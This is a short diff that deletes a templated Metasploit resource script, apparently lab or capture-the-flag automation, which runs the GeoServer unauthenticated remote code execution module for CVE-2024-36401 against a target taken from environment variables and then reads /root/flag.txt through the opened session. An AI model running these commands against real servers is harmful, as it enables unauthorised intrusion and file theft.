@@ -1,7 +1,0 @@
-use exploit/multi/http/geoserver_unauth_rce_cve_2024_36401
-set RHOSTS <%= ENV['TARGET_IP'] %>
-set RPORT <%= ENV['TARGET_PORT'] %>
-run -j
-sleep 5
-sessions -c "cat /root/flag.txt" -i 1
-exit -y
